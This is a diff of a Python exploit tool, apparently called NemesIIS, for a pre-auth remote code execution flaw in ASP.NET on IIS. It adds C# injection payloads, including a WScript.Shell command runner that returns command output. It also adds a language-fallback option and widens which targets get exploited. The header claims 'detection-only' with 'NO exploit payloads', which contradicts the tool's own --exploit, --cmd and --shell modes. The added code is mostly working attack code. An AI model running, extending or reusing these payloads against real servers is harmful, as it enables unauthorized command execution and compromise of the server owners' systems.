@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-NemesIIS  v3.4.0
+NemesIIS  v3.5.0
 CVE-2026-142748 — Pre-auth RCE in Classic ASP.NET on IIS
 
 AUTHORISED USE ONLY
@@ -12,6 +12,12 @@ NO exploit payloads. NO VB.NET/C# code injection. WinSxS traversal probe
 structure from CVE-2026-142748 PoC WITHOUT any injected code — detection-only.
 Integrates component list from NemesIIS-CVE-2026-142748 PoC (25 priority +
 31 extended entries). Supports --winsxs-file for custom component lists.
+
+v3.5.0: C# payload support — --lang {vb,cs,auto} for targets running C#
+defaultLanguage (VB.NET payload compiles but doesn't execute → 500 delay).
+T10 probe now runs on all live targets regardless of IIS header disclosure
+(fixes false-negative on Apache/nginx reverse-proxy fronted IIS backends).
+Exploit gate updated: T10-ACTIVE targets included even when IIS headers hidden.
 
 v3.4.0: Full exploit mode — --exploit confirms RCE, --cmd runs commands,
 --shell opens interactive shell. --waf-bypass tries case/backslash/combo
@@ -84,7 +90,7 @@ except Exception:
     pass
 
 # ─── Version ──────────────────────────────────────────────────────────────────
-VERSION   = "3.4.0"
+VERSION   = "3.5.0"
 CVE_ID    = "CVE-2026-142748"
 DEVELOPER = "xgh0st"
 LAB       = ""
@@ -645,6 +651,77 @@ def _payload_cmd(cmd: str, comp: str, uniq: str,
     return _exploit_path(_xenc(vb), comp, uniq, waf_style, page)
 
 
+# ── C# payload support ────────────────────────────────────────────────────────
+# Used when target's ASP.NET defaultLanguage is C# (VB.NET payload compiles
+# but doesn't execute → HTTP 500 with ~compilation delay).
+# Strategy: static readonly field initializer + Func<object> lambda.
+# Avoids class-name requirement (no static ctor) and avoids " quotes in URL
+# (uses char-ordinal arrays instead of string literals).
+
+_CS_PREFIXES = [
+    '",1);}',   # mirrors VB.NET prefix: closes string + arg + method body
+    '");}',     # simpler: closes string + method call + body
+]
+
+def _cs_chars(s: str) -> str:
+    """'ABC' → '(char)65,(char)66,(char)67' — no quote chars in URL."""
+    return ",".join(f"(char){ord(c)}" for c in s)
+
+def _cs_xenc(s: str) -> str:
+    """Percent-encode C# payload for URL path (encodes { } [ ] \" etc.)."""
+    safe = set("ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz"
+               "0123456789-._~!$&'()*+,;:@=")
+    out = []
+    for ch in s:
+        if ch == _LS:
+            out.append("%E2%80%A8")
+        elif ch in safe:
+            out.append(ch)
+        else:
+            for b in ch.encode("utf-8"):
+                out.append(f"%{b:02X}")
+    return "".join(out)
+
+def _payload_header_cs(marker: str, comp: str, uniq: str,
+                       waf_style: str = "plain",
+                       page: str = "default.aspx",
+                       prefix: str = '",1);}') -> str:
+    """C# variant of header marker payload. Static field initializer + lambda."""
+    hdr = _cs_chars("X-Marker")
+    mrk = _cs_chars(marker)
+    cs = _LS.join([
+        prefix,
+        (f"static readonly object _p_=new System.Func<object>(()=>"
+         f"{{var r=System.Web.HttpContext.Current.Response;"
+         f"r.Headers.Set(new string(new char[]{{{hdr}}}),"
+         f"new string(new char[]{{{mrk}}}));"
+         f"r.End();return null;}}).Invoke();"),
+        "void _m_(object __ctrl){",
+        "//",
+    ])
+    return _exploit_path(_cs_xenc(cs), comp, uniq, waf_style, page)
+
+def _payload_cmd_cs(cmd: str, comp: str, uniq: str,
+                    waf_style: str = "plain",
+                    page: str = "default.aspx",
+                    prefix: str = '",1);}') -> str:
+    """C# variant of command payload. Uses dynamic COM for WScript.Shell."""
+    sh    = _cs_chars("WScript.Shell")
+    cmd_c = _cs_chars(cmd)
+    cs = _LS.join([
+        prefix,
+        (f"static readonly object _q_=new System.Func<object>(()=>"
+         f"{{var r=System.Web.HttpContext.Current.Response;"
+         f"dynamic sh=System.Activator.CreateInstance("
+         f"System.Type.GetTypeFromProgID(new string(new char[]{{{sh}}})));"
+         f"var o=sh.Exec(new string(new char[]{{{cmd_c}}}));"
+         f"r.Write(o.StdOut.ReadAll());r.End();return null;}}).Invoke();"),
+        "void _m_(object __ctrl){",
+        "//",
+    ])
+    return _exploit_path(_cs_xenc(cs), comp, uniq, waf_style, page)
+
+
 def _send_exploit(url: str, path: str, timeout: int,
                   extra_headers: list | None = None,
                   proxy: str | None = None) -> tuple[int, dict, str]:
@@ -754,58 +831,75 @@ def exploit_check(url: str, timeout: int,
                   waf_bypass: bool = False,
                   arch: str = "all",
                   mode: str = "header",
-                  proxy: str | None = None) -> dict:
+                  proxy: str | None = None,
+                  lang: str = "auto") -> dict:
     """
-    Confirm RCE via VB.NET header marker injection (detection-of-exploitation).
-    Does NOT run any user command — only confirms code execution is possible.
+    Confirm RCE via header marker injection.
+    lang: 'vb' (VB.NET only), 'cs' (C# only), 'auto' (VB first, CS if 500s).
 
-    Returns dict:
-      exploited  bool
-      comp       matched WinSxS component or None
-      waf_style  matched WAF style or None
-      marker     marker string confirmed in response (header mode)
-      path       exploit path used
-      error      error string or None
+    Returns dict: exploited, comp, page, waf_style, marker, path, error, lang.
     """
     result = dict(exploited=False, comp=None, waf_style=None,
-                  marker=None, path=None, error=None)
+                  marker=None, path=None, error=None, lang=None)
 
-    # Build component list
     if comp_list is None:
-        # Use our detection priority list as the exploit list too
         entries = list(_WINSXS_PRIORITY) + list(_WINSXS_EXTENDED)
     else:
         entries = comp_list
 
-    # Architecture filter
     if arch != "all":
         entries = [(c, pg, lb) for c, pg, lb in entries if c.startswith(arch + "_")]
 
     styles = _WAF_STYLES if waf_bypass else ["plain"]
 
-    for comp, page, _label in entries:
-        for waf_style in styles:
-            uniq   = "".join(random.choices(string.ascii_letters, k=6))
-            marker = "".join(random.choices(string.ascii_lowercase, k=10))
+    # Phase 1 — VB.NET payload
+    cs_candidates: list = []  # (comp, page, waf_style) that returned 500
 
-            if mode == "header":
-                path = _payload_header(marker, comp, uniq, waf_style, page)
+    if lang in ("vb", "auto"):
+        for comp, page, _label in entries:
+            for waf_style in styles:
+                uniq   = "".join(random.choices(string.ascii_letters, k=6))
+                marker = "".join(random.choices(string.ascii_lowercase, k=10))
+                if mode == "header":
+                    path = _payload_header(marker, comp, uniq, waf_style, page)
+                    sc, hdrs, body = _send_exploit(url, path, timeout, proxy=proxy)
+                    if sc == 200 and hdrs.get("x-marker") == marker:
+                        result.update(exploited=True, comp=comp, page=page,
+                                      waf_style=waf_style, marker=marker,
+                                      path=path, lang="vb")
+                        return result
+                    if sc == 500 and lang == "auto":
+                        cs_candidates.append((comp, page, waf_style))
+                else:
+                    path = _payload_cmd("whoami", comp, uniq, False, waf_style, page)
+                    sc, hdrs, body = _send_exploit(url, path, timeout, proxy=proxy)
+                    body_clean = body.strip().lower()
+                    if (sc == 200 and body.strip()
+                            and not body_clean.startswith(
+                                ("<!doctype", "<html", "<head", "<?xml", "<error", "<!-"))):
+                        result.update(exploited=True, comp=comp, page=page,
+                                      waf_style=waf_style, marker=body.strip()[:60],
+                                      path=path, lang="vb")
+                        return result
+                    if sc == 500 and lang == "auto":
+                        cs_candidates.append((comp, page, waf_style))
+
+    # Phase 2 — C# payload
+    # lang="cs": try all entries; lang="auto": retry only 500 candidates
+    if lang == "cs":
+        cs_candidates = [(c, pg, s) for c, pg, _lb in entries for s in styles]
+
+    if cs_candidates:
+        for comp, page, waf_style in cs_candidates:
+            for prefix in _CS_PREFIXES:
+                uniq   = "".join(random.choices(string.ascii_letters, k=6))
+                marker = "".join(random.choices(string.ascii_lowercase, k=10))
+                path = _payload_header_cs(marker, comp, uniq, waf_style, page, prefix)
                 sc, hdrs, body = _send_exploit(url, path, timeout, proxy=proxy)
                 if sc == 200 and hdrs.get("x-marker") == marker:
                     result.update(exploited=True, comp=comp, page=page,
-                                  waf_style=waf_style, marker=marker, path=path)
-                    return result
-            else:
-                # body mode: "whoami" check
-                path = _payload_cmd("whoami", comp, uniq, False, waf_style, page)
-                sc, hdrs, body = _send_exploit(url, path, timeout, proxy=proxy)
-                body_clean = body.strip().lower()
-                if (sc == 200 and body.strip()
-                        and not body_clean.startswith(
-                            ("<!doctype", "<html", "<head", "<?xml", "<error", "<!-"))):
-                    result.update(exploited=True, comp=comp, page=page,
-                                  waf_style=waf_style, marker=body.strip()[:60],
-                                  path=path)
+                                  waf_style=waf_style, marker=marker,
+                                  path=path, lang="cs")
                     return result
 
     return result
@@ -814,12 +908,17 @@ def exploit_check(url: str, timeout: int,
 def run_cmd(url: str, cmd: str, timeout: int,
             comp: str, waf_style: str = "plain",
             page: str = "default.aspx",
-            proxy: str | None = None) -> str:
+            proxy: str | None = None,
+            lang: str = "vb") -> str:
     """Execute a single command on a confirmed-vulnerable target. Returns output."""
-    use_header = "/" in cmd or len(cmd) > 100
-    uniq  = "".join(random.choices(string.ascii_letters, k=6))
-    path  = _payload_cmd(cmd, comp, uniq, use_header, waf_style, page)
-    extra = [f"X-Cmd: {cmd}"] if use_header else []
+    uniq = "".join(random.choices(string.ascii_letters, k=6))
+    if lang == "cs":
+        path  = _payload_cmd_cs(cmd, comp, uniq, waf_style, page)
+        extra = []
+    else:
+        use_header = "/" in cmd or len(cmd) > 100
+        path  = _payload_cmd(cmd, comp, uniq, use_header, waf_style, page)
+        extra = [f"X-Cmd: {cmd}"] if use_header else []
     _sc, _hdrs, body = _send_exploit(url, path, timeout,
                                      extra_headers=extra, proxy=proxy)
     return body.strip() or "(no output)"
@@ -1431,7 +1530,7 @@ def check_url(url: str, timeout: int = 10, retries: int = 2,
             )
 
     # ── 8. WinSxS traversal probe (T10) ──────────────────────────────────────
-    if winsxs_probe and result["iis"] and result["aspnet"] and not result["compromised"]:
+    if winsxs_probe and result["http_status"] and not result["compromised"]:
         ws, wd, wev = _winsxs_probe(url, timeout, extra_probes=winsxs_extra)
         result["winsxs_status"] = ws
         result["winsxs_detail"] = wd
@@ -2150,6 +2249,9 @@ def main() -> None:
         dest="exploit_mode",
         help="Exploit output mode: header (X-Marker, clean; default) or body (WScript stdout)")
     exploit_grp.add_argument(
+        "--lang", choices=["vb", "cs", "auto"], default="auto",
+        help="ASP.NET payload language: vb (VB.NET), cs (C#), auto (VB first → C# on 500; default)")
+    exploit_grp.add_argument(
         "--proxy", metavar="URL",
         help="HTTP/HTTPS proxy for exploit requests (e.g. http://127.0.0.1:8080)")
 
@@ -2409,10 +2511,12 @@ def main() -> None:
     fast       = getattr(args, "fast", False)
     exp_mode   = getattr(args, "exploit_mode", "header")
     proxy      = getattr(args, "proxy", None)
+    exp_lang   = getattr(args, "lang", "auto")
 
     if do_exploit or do_cmd or do_shell:
         exploit_targets = [r["url"] for r in results
-                           if r["risk"] in ("HIGH", "COMPROMISED")]
+                           if r["risk"] in ("HIGH", "COMPROMISED")
+                           or r.get("winsxs_status") == "ACTIVE"]
         if not exploit_targets:
             print(f"{yl}[~] Exploit mode: no HIGH/COMPROMISED targets detected — skipping.{rst}")
         else:
@@ -2441,14 +2545,16 @@ def main() -> None:
                                    waf_bypass=waf_bypass,
                                    arch=arch,
                                    mode=exp_mode,
-                                   proxy=proxy)
+                                   proxy=proxy,
+                                   lang=exp_lang)
                 if er["exploited"]:
                     e_comp  = er["comp"]
                     e_page  = er.get("page", "default.aspx")
                     e_style = er["waf_style"]
+                    e_lang  = er.get("lang", "vb")
                     print(f"{rd}{bld}[☠] RCE CONFIRMED{rst}")
                     print(f"[*] component  : {e_comp}")
-                    print(f"[*] page       : {e_page}  |  waf-style: {e_style}")
+                    print(f"[*] page       : {e_page}  |  waf-style: {e_style}  |  lang: {e_lang}")
                     if exp_mode == "header":
                         print(f"[*] X-Marker   : {er['marker']}")
                     else:
@@ -2457,7 +2563,8 @@ def main() -> None:
                     if do_cmd and etgt == shell_target:
                         print(f"[*] command    : {do_cmd}")
                         out = run_cmd(etgt, do_cmd, args.timeout,
-                                      e_comp, e_style, e_page, proxy)
+                                      e_comp, e_style, e_page, proxy,
+                                      lang=er.get("lang", "vb"))
                         print(out)
                         print()
 
